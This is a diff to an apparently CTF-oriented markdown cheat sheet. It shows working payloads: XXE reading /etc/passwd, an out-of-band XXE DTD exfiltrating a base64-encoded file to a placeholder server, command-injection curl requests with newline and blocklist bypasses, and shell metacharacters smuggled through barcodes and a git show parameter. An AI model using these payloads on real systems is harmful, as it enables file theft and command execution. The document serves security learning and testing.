@@ -3,6 +3,7 @@
 XXE payloads, XML injection, PHP variable-variable tricks, sequential regex bypasses, command injection, and GraphQL exploitation. For core server-side injection (PHP type juggling, file inclusion, SSTI, SSRF), see [server-side.md](server-side.md).
 
 ## Table of Contents
+
 - [XXE (XML External Entity)](#xxe-xml-external-entity)
   - [Basic XXE](#basic-xxe)
   - [OOB XXE with External DTD](#oob-xxe-with-external-dtd)
@@ -27,6 +28,7 @@ XXE payloads, XML injection, PHP variable-variable tricks, sequential regex bypa
 ## XXE (XML External Entity)
 
 ### Basic XXE
+
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
@@ -34,7 +36,9 @@ XXE payloads, XML injection, PHP variable-variable tricks, sequential regex bypa
 ```
 
 ### OOB XXE with External DTD
+
 Host evil.dtd:
+
 ```xml
 <!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/flag.txt">
 <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'https://YOUR-SERVER/flag?b64=%file;'>">
@@ -181,6 +185,7 @@ curl "http://target/" --data 'input=<img sron=c onerror=alert(1)>'
 ## Command Injection
 
 ### Newline Bypass
+
 ```bash
 curl -X POST http://target/ --data-urlencode "target=127.0.0.1
 cat flag.txt"
@@ -188,6 +193,7 @@ curl -X POST http://target/ -d "ip=127.0.0.1%0acat%20flag.txt"
 ```
 
 ### Incomplete Blocklist Bypass
+
 When cat/head/less blocked: `sed -n p flag.txt`, `awk '{print}'`, `tac flag.txt`
 Common missed: `;` semicolons, backticks, `$()` substitution
 
@@ -214,9 +220,11 @@ When a service processes images containing barcodes (via zbar/zxing), multiple b
 
 1. **Create valid barcode:** Generate UPC/EAN-13 barcode that passes type validation
 2. **Create injection barcode:** Generate Code128 barcode containing shell metacharacters:
+
    ```text
    test", "node": "hi'; cat /flag > /tmp/out; #
    ```
+
 3. **Combine into single image:** `montage valid.png malicious.png -tile 2x1 combined.png`
 4. **Upload:** Scanner reads both barcodes, concatenates values, and passes to a system() call or JSON parser
 
@@ -243,6 +251,7 @@ GET /file/test%22%0acat%20/home/ctf/flag.txt%0aecho%20%22 HTTP/1.1
 ```
 
 Decoded, this becomes:
+
 ```bash
 git show "test"
 cat /home/ctf/flag.txt
